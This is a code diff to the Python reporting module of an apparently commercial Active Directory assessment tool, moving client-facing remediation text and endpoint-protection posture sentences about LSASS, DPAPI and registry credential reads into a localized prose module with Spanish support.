-    r"\b(?:the\s+)?(?:(?:client authentication|enrollment-agent|schema V1|misconfigured)\s+)?"
-    r"(?:certificate\s+)?template\s+" + re.escape(_TEMPLATE_FALLBACK),
-    re.IGNORECASE,
-)
+
+#: Per report language, the words authored prose puts before ``{template}``
+#: (matched case-insensitively, then the fallback phrase). A language without
+#: an entry never collapses, which leaves the doubled phrase readable.
+_TEMPLATE_FALLBACK_LEAD_INS: dict[str, str] = {
+    "en": (
+        r"\b(?:the\s+)?(?:(?:client authentication|enrollment-agent|schema V1|misconfigured)\s+)?"
+        r"(?:certificate\s+)?template\s+"
+    ),
+    "es": (
+        r"\b(?:la\s+)?plantilla(?:\s+de\s+(?:certificado(?:\s+mal\s+configurada)?"
+        r"|autenticación\s+de\s+cliente|agente\s+de\s+inscripción|esquema\s+V1))?\s+"
+    ),
+}
 
 
 def collapse_template_fallback(text: str) -> str:
@@ -11210,19 +12642,20 @@ def collapse_template_fallback(text: str) -> str:
 
     Only the fallback phrase is touched; a real template name is never altered.
     """
-    if _TEMPLATE_FALLBACK not in text:
+    from adscan_core.reporting.i18n.runtime import active_report_language  # noqa: PLC0415
+
+    fallback = _prose.template_fallback()
+    lead_in = _TEMPLATE_FALLBACK_LEAD_INS.get(active_report_language())
+    if not lead_in or fallback not in text:
         return text
+    doubled = re.compile(lead_in + re.escape(fallback), re.IGNORECASE)
 
     def _replace(match: re.Match[str]) -> str:
         # A sentence that opened on the doubled phrase ("Certificate template
         # the affected ...") keeps its capital.
-        return (
-            _TEMPLATE_FALLBACK[:1].upper() + _TEMPLATE_FALLBACK[1:]
-            if match.group(0)[:1].isupper()
-            else _TEMPLATE_FALLBACK
-        )
+        return fallback[:1].upper() + fallback[1:] if match.group(0)[:1].isupper() else fallback
 
-    return _DOUBLED_TEMPLATE_FALLBACK.sub(_replace, text)
+    return doubled.sub(_replace, text)
 
 
 def render_step_manual_command(step: dict[str, Any]) -> str:
@@ -11266,13 +12699,7 @@ def render_step_manual_command(step: dict[str, Any]) -> str:
 #: sysadmin reads the name of the principal that legitimately holds the right
 #: and knows where the real fix belongs. Client-facing prose: it lands verbatim
 #: in the PDF deliverable and the web attack-path panel.
-_STRUCTURAL_HIERARCHY_REMEDIATION: str = (
-    "No change is required at this step: {source} is part of the domain's Tier 0 "
-    "control plane, so this relationship is how Active Directory is built rather "
-    "than a misconfiguration. When this step sits inside a longer chain, the "
-    "exposure belongs to the earlier step that lets a lower-privileged principal "
-    "take control of {source}. Remediate there."
-)
+_STRUCTURAL_HIERARCHY_REMEDIATION: str = _prose.STRUCTURAL_HIERARCHY_REMEDIATION
 
 #: Group-membership relations whose per-edge remediation removes a MEMBER (not a
 #: right) from the target group — the family for which a dynamic well-known
@@ -11286,16 +12713,7 @@ _MEMBERSHIP_RELATIONS: frozenset[str] = frozenset({"memberof"})
 #: advice redirects to the only real fix: scope what the identity is GRANTED.
 #: Client-facing prose: lands verbatim in the PDF deliverable and the web panel.
 _DYNAMIC_IDENTITY_MEMBERSHIP_REMEDIATION: tuple[str, ...] = (
-    "{source} is a member of {target} because Windows assigns that membership "
-    "automatically at logon; {target} has no editable member list, so the "
-    "membership itself cannot be removed. Remediate the earlier step instead: "
-    "scope what {target} is GRANTED. Tighten the ACL or the world-readable "
-    "attribute the chain abused so that {target} no longer confers that access "
-    "(for example, restrict read permission on the account attribute that leaked "
-    "a credential to a named, tier-appropriate group).",
-    "Audit every object whose DACL grants rights to {target}, and replace the "
-    "broad grant with a specific, tier-appropriate group. Verify with dsacls or "
-    '(Get-Acl "AD:{target_dn}").Access.',
+    _prose.DYNAMIC_IDENTITY_MEMBERSHIP_REMEDIATION
 )
 
 
@@ -11333,7 +12751,7 @@ def _step_source_is_tier0_direct(step: dict[str, Any]) -> bool:
     if stamped:
         return stamped == PrivilegeTier.TIER0_DIRECT.value
     source_label = _extract_step_placeholders(step).get("source") or ""
-    if not source_label or source_label == "the source principal":
+    if not source_label or source_label == _prose.source_fallback():
         return False
     return is_structural_hierarchy_source({"name": source_label})
 
@@ -11462,9 +12880,12 @@ def render_step_remediation_items(step: dict[str, Any]) -> list[tuple[str, str]]
     if not isinstance(step, dict):
         return []
     relation_raw = step.get("action") or step.get("relation") or step.get("type") or ""
-    entry = get_attack_step_entry(str(relation_raw))
-    if entry is None:
+    english_entry = get_attack_step_entry(str(relation_raw))
+    if english_entry is None:
         return []
+    # Origins name the AUTHORED English instruction in every language, so a
+    # consumer comparing them groups the same bullets whatever the report says.
+    entry = localized_step_entry(english_entry)
 
     _rem_details = step.get("details") if isinstance(step.get("details"), dict) else {}
     _rem_domain = str(_rem_details.get("domain") or "").strip()
@@ -11507,8 +12928,29 @@ def render_step_remediation_items(step: dict[str, Any]) -> list[tuple[str, str]]
                     line = line.replace("DOMAIN\\", f"{netbios}\\")
             if trustee:
                 line = re.sub(r"<trustee>", trustee, line, flags=re.IGNORECASE)
+            if account:
+                # Quoted per PowerShell context, exactly as the finding path does.
+                line = substitute_powershell_value(line, "<ACCOUNT>", account)
             resolved.append((origin, degrade_canonical_tokens(line)))
         return resolved
+
+    def _step_account() -> str:
+        """The step's target as the account a technique line names, or ``""``.
+
+        ``<ACCOUNT>`` is the subject of the finding: the account whose secret is
+        exposed, roastable or reset. On a step that subject is the target, and
+        it is named only when the directory says the target is a domain USER
+        (its kind and its domain SID), never from the shape of its name. Anything
+        else stays the obvious fill-in.
+        """
+        kind = str(_rem_details.get("target_kind") or "").strip().lower()
+        sid = str(_rem_details.get("target_sid") or "").strip().upper()
+        sam = str(_rem_details.get("target_samaccountname") or "").strip()
+        if kind != "user" or not sam or not sid.startswith("S-1-5-21-"):
+            return ""
+        return sam.lower()
+
+    account = _step_account()
 
     def _step_trustee() -> str:
         """The step's source as the holder a technique line names, or ``""``.
@@ -11550,20 +12992,23 @@ def render_step_remediation_items(step: dict[str, Any]) -> list[tuple[str, str]]
         not exist, under the line saying no change is required. Such lines are
         dropped there; the object-free standing advice stays.
         """
-        prose = resolve_technique_prose(getattr(entry, "vuln_key", None))
-        remediation = prose.get("remediation")
-        items = (
-            list(remediation)
-            if isinstance(remediation, (list, tuple))
-            else [remediation]
-            if isinstance(remediation, str)
-            else []
-        )
+        def _items(prose: dict[str, Any]) -> list[Any]:
+            remediation = prose.get("remediation")
+            if isinstance(remediation, (list, tuple)):
+                return list(remediation)
+            return [remediation] if isinstance(remediation, str) else []
+
+        vuln_key = getattr(entry, "vuln_key", None)
+        english_items = _items(resolve_technique_prose(vuln_key, lang=SOURCE_LANGUAGE))
+        items = _items(resolve_technique_prose(vuln_key))
+        if len(items) != len(english_items):  # pragma: no cover - guard 4 keeps them positional
+            items = english_items
         lines = [
-            (f"vuln_catalog:{cleaned}", cleaned)
-            for item in items
-            if (cleaned := _clean_bullet(item))
-            and not (drop_holder_lines and names_finding_object(cleaned))
+            (f"vuln_catalog:{origin}", cleaned)
+            for english_item, item in zip(english_items, items)
+            if (origin := _clean_bullet(english_item))
+            and (cleaned := _clean_bullet(item))
+            and not (drop_holder_lines and names_finding_object(origin))
         ]
         return _fill_env(lines)
 
@@ -11578,8 +13023,9 @@ def render_step_remediation_items(step: dict[str, Any]) -> list[tuple[str, str]]
             (
                 f"{STEP_SPECIFIC_REMEDIATION_ORIGIN_PREFIX}"
                 f"{_STRUCTURAL_HIERARCHY_REMEDIATION}",
-                _STRUCTURAL_HIERARCHY_REMEDIATION.format(
-                    source=placeholders.get("source") or "this principal"
+                tr(
+                    _STRUCTURAL_HIERARCHY_REMEDIATION,
+                    source=placeholders.get("source") or _prose.this_principal(),
                 ),
             ),
             *technique,
@@ -11598,22 +13044,17 @@ def render_step_remediation_items(step: dict[str, Any]) -> list[tuple[str, str]]
     ):
         placeholders = _extract_step_placeholders(step)
         return [
-            (f"dynamic_identity:{line}", line.format(**placeholders))
+            (f"dynamic_identity:{line}", tr(line, **placeholders))
             for line in _DYNAMIC_IDENTITY_MEMBERSHIP_REMEDIATION
         ]
 
     if entry.remediation_steps:
-        placeholders = _extract_step_placeholders(step)
+        placeholders = _prose_placeholders(_extract_step_placeholders(step))
         rendered: list[tuple[str, str]] = []
-        for item in entry.remediation_steps:
-            try:
-                filled = item.format(**placeholders)
-            except (KeyError, IndexError):
-                filled = item
-                for k, v in placeholders.items():
-                    filled = filled.replace("{" + k + "}", v)
+        for english_item, item in zip(english_entry.remediation_steps, entry.remediation_steps):
+            filled = fill_step_template(item, placeholders)
             rendered.append(
-                (f"remediation_steps:{item}", collapse_template_fallback(filled))
+                (f"remediation_steps:{english_item}", collapse_template_fallback(filled))
             )
         return _fill_env(rendered)
     # Fallback: pull the canonical static remediation from VULN_CATALOG via the
@@ -11648,7 +13089,10 @@ def verification_template_for_entry(entry: AttackStepCatalogEntry) -> dict[str, 
     shape and no command ever carries a comment, migrated or not. Cached per
     relation; the catalog is immutable after import.
     """
-    cached = _VERIFICATION_TEMPLATE_CACHE.get(entry.relation)
+    # Only the catalog's own entries are cached: a translated entry (same
+    # relation, translated intros) must never read or write the English slot.
+    cacheable = ATTACK_STEP_CATALOG.get(entry.relation) is entry
+    cached = _VERIFICATION_TEMPLATE_CACHE.get(entry.relation) if cacheable else None
     if cached is not None:
         return cached
     if isinstance(entry.verification, dict):
@@ -11682,7 +13126,8 @@ def verification_template_for_entry(entry: AttackStepCatalogEntry) -> dict[str, 
         if builder:
             template["exploit_builder"] = builder
         template["authored"] = False
-    _VERIFICATION_TEMPLATE_CACHE[entry.relation] = template
+    if cacheable:
+        _VERIFICATION_TEMPLATE_CACHE[entry.relation] = template
     return template
 
 
@@ -11713,27 +13158,19 @@ def _render_command(template: str, placeholders: dict[str, str]) -> str:
 #: What an intro SENTENCE says when a value the command needs is unknown. A
 #: ``<privileged_user>`` fill-in is right inside a command and wrong inside a
 #: sentence, so prose reads the plain phrase instead.
-_INTRO_FALLBACKS: dict[str, str] = {
-    "impersonated_user": "a privileged account",
-    "ca_name": "the certificate authority",
-    "template_name": "the certificate template",
-    "target_spn": "the service",
-    "dc_fqdn": "the domain controller",
-    "dc_ip": "the domain controller",
-    "domain": "the domain",
-    "executing_principal": "the account that holds the right",
-    "auth_user": "the scan account",
-}
+_INTRO_FALLBACKS: dict[str, str] = _prose.INTRO_FALLBACKS
 
 
 def _render_intro(template: str, placeholders: dict[str, str]) -> str:
     """Fill one intro (prose) template with the readable display values."""
-    rendered = template
+    values: dict[str, str] = {}
     for key, value in placeholders.items():
         if value.startswith("<") and key in _INTRO_FALLBACKS:
-            value = _INTRO_FALLBACKS[key]
-        rendered = rendered.replace("{" + key + "}", value)
-    return degrade_canonical_tokens(rendered)
+            value = _prose.intro_fallback(key) or value
+        values[key] = value
+    # One pass through the shared slot fill, so the spacing around a value is
+    # the language's (a Chinese fallback phrase takes no space on its Han side).
+    return degrade_canonical_tokens(fill_slots(template, _STEP_TEMPLATE_SLOT, values))
 
 
 def _step_principal_for(placeholders: dict[str, str]) -> Any:
@@ -11785,13 +13222,18 @@ def _render_verification_from_template(
     *,
     target_object_class: str,
     principal_for: Any = None,
+    command_placeholders: dict[str, str] | None = None,
 ) -> dict[str, Any]:
     """Fill a structured template against one step's placeholders.
 
     ``principal_for`` resolves the account each command runs as from its
     declared ``requires`` (``adscan_core.reporting.command_principal``); it
-    defaults to the step's own resolver.
+    defaults to the step's own resolver. ``command_placeholders`` fill the
+    COMMANDS (default: ``placeholders``): a translated render passes the
+    source-language values so a prose fallback that lands in a command stays
+    the English one, and a command is never translated.
     """
+    command_values = command_placeholders if command_placeholders is not None else placeholders
     # A read-only verify query runs as the account the scan authenticated as,
     # so a legacy ``<user>`` fill-in in a VERIFY command takes that account when
     # the scan recorded it. Exploit commands keep their own principal.
@@ -11809,9 +13251,9 @@ def _render_verification_from_template(
         )
     return render_verification(
         to_render,
-        lambda text: _render_command(text, placeholders),
+        lambda text: _render_command(text, command_values),
         substitute_intro=lambda text: _render_intro(text, placeholders),
-        principal_for=principal_for or _step_principal_for(placeholders),
+        principal_for=principal_for or _step_principal_for(command_values),
     )
 
 
@@ -11830,7 +13272,7 @@ def render_step_verification(step: dict[str, Any]) -> dict[str, Any]:
     if not isinstance(step, dict):
         return empty
     relation_raw = step.get("action") or step.get("relation") or step.get("type") or ""
-    entry = get_attack_step_entry(str(relation_raw))
+    entry = _localized_step_entry_for(str(relation_raw))
     if entry is None:
         return empty
     template = verification_template_for_entry(entry)
@@ -11840,7 +13282,10 @@ def render_step_verification(step: dict[str, Any]) -> dict[str, Any]:
         details, placeholders.get("target", "")
     )
     rendered = _render_verification_from_template(
-        template, placeholders, target_object_class=target_object_class
+        template,
+        placeholders,
+        target_object_class=target_object_class,
+        command_placeholders=_source_language_placeholders(step, placeholders),
     )
     if _is_refused_password_reset_step(str(relation_raw), details):
         # ADscan refuses this reset because a running system depends on the
@@ -11851,6 +13296,27 @@ def render_step_verification(step: dict[str, Any]) -> dict[str, Any]:
         # independently checkable.
         rendered = {**rendered, "exploit": []}
     return rendered
+
+
+def _source_language_placeholders(
+    step: dict[str, Any], placeholders: dict[str, str]
+) -> dict[str, str]:
+    """The step's placeholders in the source language, for filling commands.
+
+    The prose fill-ins (a fallback such as ``{template}`` when the step names no
+    template) follow the report language; a command that carries one must not.
+    Returns ``placeholders`` itself when the render is already in the source
+    language.
+    """
+    from adscan_core.reporting.i18n.runtime import (  # noqa: PLC0415
+        active_report_language,
+        report_language_scope,
+    )
+
+    if active_report_language() == SOURCE_LANGUAGE:
+        return placeholders
+    with report_language_scope(SOURCE_LANGUAGE):
+        return _extract_step_placeholders(step)
 
 
 def _is_refused_password_reset_step(relation: str, details: dict[str, Any]) -> bool:
@@ -11907,57 +13373,14 @@ def render_step_verify(step: dict[str, Any]) -> dict[str, str]:
 
 # Outcome half of a DID_NOT_COMPLETE cell, stated identically everywhere so the
 # disclaimer phrase is one string a test can assert against.
-_LSASS_DID_NOT_COMPLETE_LEAD = (
-    "The LSASS credential read did not complete on this host; the cause was "
-    "not conclusively determined."
-)
+_LSASS_DID_NOT_COMPLETE_LEAD = _prose.LSASS_DID_NOT_COMPLETE_LEAD
 
+#: Cell to its sentences (``attack_step_prose``). SUCCEEDED x POSTURE_UNKNOWN
+#: has no cell: endpoint posture was not assessed, so there is nothing honest
+#: to state. The joined English form is kept for the honesty tests.
+_LSASS_POSTURE_PARTS: dict[str, tuple[str, ...]] = _prose.LSASS_POSTURE_PARTS
 _LSASS_POSTURE_PHRASES: dict[str, str] = {
-    # ── SUCCEEDED × observed posture — assert the PROVEN positive fact ──────
-    "succeeded__edr_av_active": (
-        "Endpoint protection was active on this host (endpoint detection and "
-        "response ({product}) alongside antivirus), and the credentials in "
-        "LSASS were recovered regardless."
-    ),
-    "succeeded__edr_only": (
-        "Endpoint detection and response ({product}) was active on this host, "
-        "and the credentials in LSASS were recovered regardless."
-    ),
-    "succeeded__av_only": (
-        "Antivirus ({product}) was active on this host with no endpoint "
-        "detection and response observed, and the credentials in LSASS were "
-        "recovered."
-    ),
-    "succeeded__none_observed": (
-        "No endpoint protection was observed on this host, and the credentials "
-        "in LSASS were recovered."
-    ),
-    # SUCCEEDED × POSTURE_UNKNOWN emits NO sentence (see the render helper) —
-    # endpoint posture was not assessed, so there is nothing honest to state.
-    # ── DID_NOT_COMPLETE × observed posture — two facts side by side, ZERO cause ─
-    # NOTE: these are plain (non-f) strings — ``{product}`` MUST survive as a
-    # literal placeholder for ``str.format`` at render time. The disclaimer lead
-    # is concatenated in, not f-interpolated (an f-string would try to resolve
-    # ``{product}`` at definition time -> NameError).
-    "attempted__edr_av_active": (
-        _LSASS_DID_NOT_COMPLETE_LEAD + " Endpoint protection was active here "
-        "(endpoint detection and response ({product}) alongside antivirus), "
-        "recorded as context, not as the cause."
-    ),
-    "attempted__edr_only": (
-        _LSASS_DID_NOT_COMPLETE_LEAD + " Endpoint detection and response "
-        "({product}) was active here, recorded as context, not as the cause."
-    ),
-    "attempted__av_only": (
-        _LSASS_DID_NOT_COMPLETE_LEAD + " Antivirus ({product}) was active here, "
-        "recorded as context, not as the cause."
-    ),
-    "attempted__none_observed": (
-        _LSASS_DID_NOT_COMPLETE_LEAD + " No endpoint protection was observed here."
-    ),
-    # DID_NOT_COMPLETE × POSTURE_UNKNOWN — the neutral outcome-only fallback:
-    # no posture claim at all.
-    "attempted__posture_unknown": _LSASS_DID_NOT_COMPLETE_LEAD,
+    key: _prose.english_text(parts) for key, parts in _LSASS_POSTURE_PARTS.items()
 }
 
 
@@ -11982,7 +13405,7 @@ def _lsass_posture_state_key(
 
 
 def _render_two_state_posture_context(
-    step: dict[str, Any], *, outcome_field: str, phrases: dict[str, str]
+    step: dict[str, Any], *, outcome_field: str, phrases: dict[str, tuple[str, ...]]
 ) -> str:
     """Render a two-state (succeeded / attempted) posture sentence.
 
@@ -12025,23 +13448,17 @@ def _render_two_state_posture_context(
     if outcome_raw == "succeeded" and posture_key == "posture_unknown":
         return ""
 
-    template = phrases.get(f"{outcome_raw}__{posture_key}")
-    if not template:
+    parts = phrases.get(f"{outcome_raw}__{posture_key}")
+    if not parts:
         return ""
-    if "{product}" not in template:
-        return template
-
     products = details.get("endpoint_products")
     names = [
         str(name).strip()
         for name in (products if isinstance(products, (list, tuple)) else [])
         if str(name).strip()
     ]
-    product_display = ", ".join(names) if names else "endpoint protection"
-    try:
-        return template.format(product=product_display)
-    except (KeyError, IndexError):
-        return template.replace("{product}", product_display)
+    product_display = ", ".join(names) if names else _prose.product_fallback()
+    return _prose.render_parts(parts, product=product_display)
 
 
 def render_lsass_posture_context(step: dict[str, Any]) -> str:
@@ -12064,7 +13481,7 @@ def render_lsass_posture_context(step: dict[str, Any]) -> str:
     was never stamped renders nothing rather than a bogus claim.
     """
     return _render_two_state_posture_context(
-        step, outcome_field="lsass_dump_outcome", phrases=_LSASS_POSTURE_PHRASES
+        step, outcome_field="lsass_dump_outcome", phrases=_LSASS_POSTURE_PARTS
     )
 
 
@@ -12084,56 +13501,11 @@ def render_lsass_posture_context(step: dict[str, Any]) -> str:
 # needs.
 # ---------------------------------------------------------------------------
 
-_DPAPI_DID_NOT_COMPLETE_LEAD = (
-    "The DPAPI-protected secret read did not complete on this host; the cause "
-    "was not conclusively determined."
-)
+_DPAPI_DID_NOT_COMPLETE_LEAD = _prose.DPAPI_DID_NOT_COMPLETE_LEAD
 
+_DPAPI_POSTURE_PARTS: dict[str, tuple[str, ...]] = _prose.DPAPI_POSTURE_PARTS
 _DPAPI_POSTURE_PHRASES: dict[str, str] = {
-    # ── SUCCEEDED × observed posture — assert the PROVEN positive fact ──────
-    "succeeded__edr_av_active": (
-        "Endpoint protection was active on this host (endpoint detection and "
-        "response ({product}) alongside antivirus), and the DPAPI master keys "
-        "and the secrets they protect were recovered regardless."
-    ),
-    "succeeded__edr_only": (
-        "Endpoint detection and response ({product}) was active on this host, "
-        "and the DPAPI master keys and the secrets they protect were recovered "
-        "regardless."
-    ),
-    "succeeded__av_only": (
-        "Antivirus ({product}) was active on this host with no endpoint "
-        "detection and response observed, and the DPAPI master keys and the "
-        "secrets they protect were recovered."
-    ),
-    "succeeded__none_observed": (
-        "No endpoint protection was observed on this host, and the DPAPI "
-        "master keys and the secrets they protect were recovered."
-    ),
-    # SUCCEEDED × POSTURE_UNKNOWN emits NO sentence (see the shared render
-    # core): endpoint posture was not assessed, so there is nothing honest to
-    # state.
-    # ── DID_NOT_COMPLETE × observed posture — two facts side by side, ZERO cause ─
-    # Plain (non-f) strings: ``{product}`` MUST survive as a literal
-    # placeholder for ``str.format`` at render time.
-    "attempted__edr_av_active": (
-        _DPAPI_DID_NOT_COMPLETE_LEAD + " Endpoint protection was active here "
-        "(endpoint detection and response ({product}) alongside antivirus), "
-        "recorded as context, not as the cause."
-    ),
-    "attempted__edr_only": (
-        _DPAPI_DID_NOT_COMPLETE_LEAD + " Endpoint detection and response "
-        "({product}) was active here, recorded as context, not as the cause."
-    ),
-    "attempted__av_only": (
-        _DPAPI_DID_NOT_COMPLETE_LEAD + " Antivirus ({product}) was active "
-        "here, recorded as context, not as the cause."
-    ),
-    "attempted__none_observed": (
-        _DPAPI_DID_NOT_COMPLETE_LEAD + " No endpoint protection was observed here."
-    ),
-    # DID_NOT_COMPLETE × POSTURE_UNKNOWN — the neutral outcome-only fallback.
-    "attempted__posture_unknown": _DPAPI_DID_NOT_COMPLETE_LEAD,
+    key: _prose.english_text(parts) for key, parts in _DPAPI_POSTURE_PARTS.items()
 }
 
 
@@ -12152,7 +13524,7 @@ def render_dpapi_posture_context(step: dict[str, Any]) -> str:
     attempt ledger; only the authored sentence was missing.
     """
     return _render_two_state_posture_context(
-        step, outcome_field="dpapi_dump_outcome", phrases=_DPAPI_POSTURE_PHRASES
+        step, outcome_field="dpapi_dump_outcome", phrases=_DPAPI_POSTURE_PARTS
     )
 
 
@@ -12178,111 +13550,36 @@ def render_dpapi_posture_context(step: dict[str, Any]) -> str:
 #     twice on the SAME sensitive read, not a heuristic error-string match).
 # ---------------------------------------------------------------------------
 
-_REGISTRY_DID_NOT_COMPLETE_LEAD = (
-    "The registry-protected credential read did not complete on this host; "
-    "the cause was not conclusively determined."
-)
+_REGISTRY_DID_NOT_COMPLETE_LEAD = _prose.REGISTRY_DID_NOT_COMPLETE_LEAD
 
+_REGISTRY_POSTURE_PARTS: dict[str, tuple[str, ...]] = _prose.REGISTRY_POSTURE_PARTS
 _REGISTRY_POSTURE_PHRASES: dict[str, str] = {
-    "succeeded__edr_av_active": (
-        "Endpoint protection was active on this host (endpoint detection and "
-        "response ({product}) alongside antivirus), and the credentials were "
-        "recovered regardless."
-    ),
-    "succeeded__edr_only": (
-        "Endpoint detection and response ({product}) was active on this host, "
-        "and the credentials were recovered regardless."
-    ),
-    "succeeded__av_only": (
-        "Antivirus ({product}) was active on this host with no endpoint "
-        "detection and response observed, and the credentials were recovered."
-    ),
-    "succeeded__none_observed": (
-        "No endpoint protection was observed on this host, and the "
-        "credentials were recovered."
-    ),
-    # SUCCEEDED x POSTURE_UNKNOWN emits no sentence — see the render helper.
-    "attempted__edr_av_active": (
-        _REGISTRY_DID_NOT_COMPLETE_LEAD + " Endpoint protection was active "
-        "here (endpoint detection and response ({product}) alongside "
-        "antivirus), recorded as context, not as the cause."
-    ),
-    "attempted__edr_only": (
-        _REGISTRY_DID_NOT_COMPLETE_LEAD + " Endpoint detection and response "
-        "({product}) was active here, recorded as context, not as the cause."
-    ),
-    "attempted__av_only": (
-        _REGISTRY_DID_NOT_COMPLETE_LEAD + " Antivirus ({product}) was "
-        "active here, recorded as context, not as the cause."
-    ),
-    "attempted__none_observed": (
-        _REGISTRY_DID_NOT_COMPLETE_LEAD + " No endpoint protection was observed here."
-    ),
-    "attempted__posture_unknown": _REGISTRY_DID_NOT_COMPLETE_LEAD,
+    key: _prose.english_text(parts) for key, parts in _REGISTRY_POSTURE_PARTS.items()
 }
 
-# Basis + verification for an interference that CAN be assessed, i.e. a
-# repeated interruption on the sensitive read while a product's presence was
-# independently confirmed by fingerprinting. Two observed facts (the product
-# is active; the interruption recurred and struck only the credential stage)
-# support a named-confidence assessment. That is a different claim from
-# crediting a control we never observed, which stays forbidden: a host with
-# NO confirmed product keeps the neutral wording, because a transient service
-# fault produces the same broken pipe.
-_REGISTRY_ASSESSED_INTERFERENCE_BASIS = (
-    "ADscan assesses with high confidence that this host's endpoint protection "
-    "interrupted the read: the interruption recurred across every retry and "
-    "struck only the credential-bearing stage, which is the signature of "
-    "endpoint interception rather than a transient fault. Where more than one "
-    "product is active, which of them acted is not determined."
-)
-
-_REGISTRY_ASSESSED_INTERFERENCE_VERIFY = (
-    "Correlate this host and timeframe in your own console. A detection "
-    "there confirms the control worked as intended; its absence means the "
-    "read was interrupted without being recorded, which is itself a gap "
-    "worth investigating."
-)
+# Basis + verification for an interference that CAN be assessed: a repeated
+# interruption on the sensitive read while a product's presence was
+# independently confirmed by fingerprinting. Two observed facts support a
+# named-confidence assessment; a host with NO confirmed product keeps the
+# neutral wording, because a transient service fault produces the same broken
+# pipe.
+_REGISTRY_ASSESSED_INTERFERENCE_BASIS = _prose.REGISTRY_ASSESSED_INTERFERENCE_BASIS
+_REGISTRY_ASSESSED_INTERFERENCE_VERIFY = _prose.REGISTRY_ASSESSED_INTERFERENCE_VERIFY
 
 # ATTEMPTED x confirmed-active-product x repeated interruption. Replaces the
-# generic attempted lead outright rather than appending to it: that lead says
-# the cause was not conclusively determined and the posture clause says the
-# product is "context, not the cause", so appending a high-confidence
-# assessment would produce a paragraph that argues with itself.
+# generic attempted lead outright rather than appending to it, so the paragraph
+# never argues with itself.
+_REGISTRY_ATTEMPTED_ASSESSED_PARTS: dict[str, tuple[str, ...]] = (
+    _prose.REGISTRY_ATTEMPTED_ASSESSED_PARTS
+)
 _REGISTRY_ATTEMPTED_ASSESSED_PHRASES: dict[str, str] = {
-    "edr_av_active": (
-        "The registry-protected credential read did not complete on this "
-        "host. Endpoint protection was active throughout (endpoint detection "
-        "and response ({product}) alongside antivirus), and the pipe "
-        "carrying the read was repeatedly interrupted while retrieving "
-        "credential material. "
-        + _REGISTRY_ASSESSED_INTERFERENCE_BASIS
-        + " "
-        + _REGISTRY_ASSESSED_INTERFERENCE_VERIFY
-    ),
-    "edr_only": (
-        "The registry-protected credential read did not complete on this "
-        "host. Endpoint detection and response ({product}) was active "
-        "throughout, and the pipe carrying the read was repeatedly "
-        "interrupted while retrieving credential material. "
-        + _REGISTRY_ASSESSED_INTERFERENCE_BASIS
-        + " "
-        + _REGISTRY_ASSESSED_INTERFERENCE_VERIFY
-    ),
-    "av_only": (
-        "The registry-protected credential read did not complete on this "
-        "host. Antivirus ({product}) was active throughout, and the pipe "
-        "carrying the read was repeatedly interrupted while retrieving "
-        "credential material. "
-        + _REGISTRY_ASSESSED_INTERFERENCE_BASIS
-        + " "
-        + _REGISTRY_ASSESSED_INTERFERENCE_VERIFY
-    ),
+    key: _prose.english_text(parts) for key, parts in _REGISTRY_ATTEMPTED_ASSESSED_PARTS.items()
 }
 
+#: The access method behind a successful read, one sentence each.
+_REGISTRY_SOURCE_METHOD_SENTENCES: dict[str, str] = _prose.REGISTRY_SOURCE_METHOD_SENTENCES
 _REGISTRY_SOURCE_METHOD_CLAUSES: dict[str, str] = {
-    "inline": " The credentials were recovered via the inline registry read (no disk artifact).",
-    "savekey": " The credentials were recovered via the registry hive export method (the hive was written to disk during the read).",
+    key: " " + sentence for key, sentence in _REGISTRY_SOURCE_METHOD_SENTENCES.items()
 }
 
 
@@ -12361,15 +13658,7 @@ def render_registry_posture_context(step: dict[str, Any]) -> str:
         for name in (products if isinstance(products, (list, tuple)) else [])
         if str(name).strip()
     ]
-    product_display = ", ".join(names) if names else "endpoint protection"
-
-    def _fill(template: str) -> str:
-        if "{product}" not in template:
-            return template
-        try:
-            return template.format(product=product_display)
-        except (KeyError, IndexError):
-            return template.replace("{product}", product_display)
+    product_display = ", ".join(names) if names else _prose.product_fallback()
 
     # A product whose presence was independently confirmed, plus a repeated
     # interruption on the sensitive read, is the one combination that
@@ -12381,21 +13670,22 @@ def render_registry_posture_context(step: dict[str, Any]) -> str:
         and inline_retry_exhausted
         and product_confirmed_active
     ):
-        assessed = _REGISTRY_ATTEMPTED_ASSESSED_PHRASES.get(posture_key)
+        assessed = _REGISTRY_ATTEMPTED_ASSESSED_PARTS.get(posture_key)
         if assessed:
-            return _fill(assessed)
+            return _prose.render_parts(assessed, product=product_display)
 
     sentence = ""
     # SUCCEEDED x POSTURE_UNKNOWN: the base narrative stands alone, no
     # posture claim — same rule as LSASS.
     if not (outcome_raw == "succeeded" and posture_key == "posture_unknown"):
         cell_key = f"{outcome_raw}__{posture_key}"
-        template = _REGISTRY_POSTURE_PHRASES.get(cell_key)
-        if template:
-            sentence = _fill(template)
+        cell = _REGISTRY_POSTURE_PARTS.get(cell_key)
+        if cell:
+            sentence = _prose.render_parts(cell, product=product_display)
 
-    if outcome_raw == "succeeded" and source_method in _REGISTRY_SOURCE_METHOD_CLAUSES:
-        sentence = (sentence + _REGISTRY_SOURCE_METHOD_CLAUSES[source_method]).strip()
+    if outcome_raw == "succeeded" and source_method in _REGISTRY_SOURCE_METHOD_SENTENCES:
+        method = _prose.render_parts((_REGISTRY_SOURCE_METHOD_SENTENCES[source_method],))
+        sentence = join_sentences(part for part in (sentence, method) if part)
 
     if inline_retry_exhausted:
         # The interference clause is INDEPENDENT of whether posture was
@@ -12403,31 +13693,19 @@ def render_registry_posture_context(step: dict[str, Any]) -> str:
         # the sensitive read, and names the client's product only when its
         # presence was independently confirmed (posture_assessed AND
         # active). Never attributes causation.
-        if product_confirmed_active:
-            # Reached when the read SUCCEEDED despite the interruption (the
-            # attempted case returned its own paragraph above). The product
-            # interfered and the credentials came out anyway, which is the
-            # most useful thing the client can learn here.
-            interference = (
-                f" The pipe used for this read was repeatedly interrupted "
-                f"while retrieving credential material, with "
-                f"{product_display} active on this host throughout. "
-                + _REGISTRY_ASSESSED_INTERFERENCE_BASIS
-                + " "
-                + _REGISTRY_ASSESSED_INTERFERENCE_VERIFY
-            )
-        else:
-            interference = (
-                " The pipe used for this read was repeatedly interrupted "
-                "while retrieving credential material, for a cause not "
-                "conclusively determined."
-            )
-        sentence = (sentence + interference).strip()
+        # Reached with a confirmed product when the read SUCCEEDED despite the
+        # interruption (the attempted case returned its own paragraph above):
+        # the product interfered and the credentials came out anyway, which is
+        # the most useful thing the client can learn here.
+        interference = _prose.registry_interference_sentence(
+            product_confirmed=product_confirmed_active, product=product_display
+        )
+        sentence = join_sentences(part for part in (sentence, interference) if part)
 
     return sentence
 
 
-def resolve_technique_prose(vuln_key: str | None) -> dict[str, Any]:
